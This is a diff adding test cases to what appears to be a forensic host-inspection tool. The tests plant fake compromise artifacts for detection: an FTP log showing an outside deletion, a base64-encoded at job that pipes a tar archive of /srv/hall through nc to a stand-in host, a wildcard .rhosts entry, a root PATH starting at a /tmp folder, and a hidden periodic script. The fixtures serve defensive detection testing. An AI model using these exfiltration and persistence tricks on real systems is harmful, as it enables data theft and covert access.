@@ -1231,5 +1231,41 @@ eq("dnsmasq script from no package", ("s_dnsmasq_script", ["/opt/.hk/lease-run"]
     "dnsmasq runs a program as root whenever a lease changes. Give the program's full path."))
 fa.dnsmasq_conf_lines, fa.local_domains, fa.is_pkg_path = real_dcl, real_ld, real_pkg
 
+# --- ftpd session ops; decoded at job; host trust files; login class path; periodic local scripts
+real_rmg = fa.read_maybe_gz
+fake = {}
+fa.read_maybe_gz = lambda f, cap=2_000_000: fake[f] if f in fake else real_rmg(f, cap)
+fake["/v/xferlog.0.gz"] = ("Mar  2 10:00:00 hall ftpd[201]: connection from desk.hall.lan (10.40.0.8)\n"
+    "Mar  2 10:00:05 hall ftpd[201]: delete /srv/hall/tmp/old.txt\n"
+    "Mar  3 01:10:00 hall ftpd[377]: connection from 198.51.100.9 (198.51.100.9)\n"
+    "Mar  3 01:10:02 hall ftpd[377]: FTP LOGIN FROM 198.51.100.9 as lofty (class: default, type: REAL)\n"
+    "Mar  3 01:10:30 hall ftpd[377]: get /srv/hall/lists/rota.txt = 400 bytes\n"
+    "Mar  3 01:11:00 hall ftpd[377]: delete /srv/hall/audio/rehearsal-03.ogg\n")
+fa.glob.glob = lambda pat: ["/v/xferlog.0.gz"] if pat == "/var/log/xferlog*" else ([] if pat.startswith("/var/log/") else real_glob(pat))
+eq("ftpd outside session delete", ("s_ftpd_session_op", ["rehearsal-03.ogg"]), solve(
+    "The ftpd file-operation log (older copy) shows a session from an outside address that removed one file. Name it."))
+os.makedirs(d + "/atq", exist_ok=True)
+open(d + "/atq/a0001", "w").write("#!/bin/sh\n# atrun uid=1001\ncd /home/x\necho " + base64.b64encode(b"tar cf - /srv/hall | nc drop.mill-yard.example 7070").decode() + " | b64decode -r | sh\n")
+fa.glob.glob = lambda pat: [d + "/atq/a0001"] if pat == d + "/atq/*" else ([] if pat.startswith(("/var/at", "/var/spool", "/var/cron")) else real_glob(pat))
+eq("at job decoded host", ("s_spool_decoded", ["drop.mill-yard.example"]), solve(
+    f"A queued at(1) job in {d}/atq pipes a base64 blob to a decoder. Which host gets the data?"))
+fa.glob.glob = real_glob
+fake[H + "/.rhosts"] = "desk.hall.lan\n+ \nrelay.far-coast.example  lofty\n"
+fa.home_dirs = lambda: [H]; real_nh = fa.named_homes; fa.named_homes = lambda q: []
+real_ld = fa.local_domains; fa.local_domains = lambda: {"hall.lan"}
+eq("rhosts outside host", ("s_host_trust", ["relay.far-coast.example"]), solve(
+    "An .rhosts file lets one remote machine in without a password. Which outside host?"))
+fa.home_dirs, fa.named_homes, fa.local_domains = real_homes, real_nh, real_ld
+fake["/etc/login.conf"] = ("default:\\\n\t:path=/sbin /bin /usr/sbin /usr/bin /usr/local/sbin /usr/local/bin ~/bin:\\\n\t:umask=022:\n"
+    "root:\\\n\t:path=/tmp/.cache/sbin /sbin /bin /usr/sbin /usr/bin:\\\n\t:tc=default:\n")
+fake["/etc/login.defs"] = ""
+eq("login class path folder", ("s_login_class_path", ["/tmp/.cache/sbin"]), solve(
+    "The superuser's login class searches an extra folder for commands before the usual ones. Which folder?"))
+fake["/etc/periodic.conf"] = 'weekly_local="/etc/weekly.local"\n'
+fake["/etc/periodic.conf.local"] = 'weekly_local="/etc/weekly.local /var/db/.k/w-sync"\n'
+eq("periodic weekly extra script", ("s_periodic_local", ["/var/db/.k/w-sync"]), solve(
+    "Besides the stock local file, the weekly periodic run starts another local script. Give its path."))
+fa.read_maybe_gz = real_rmg
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
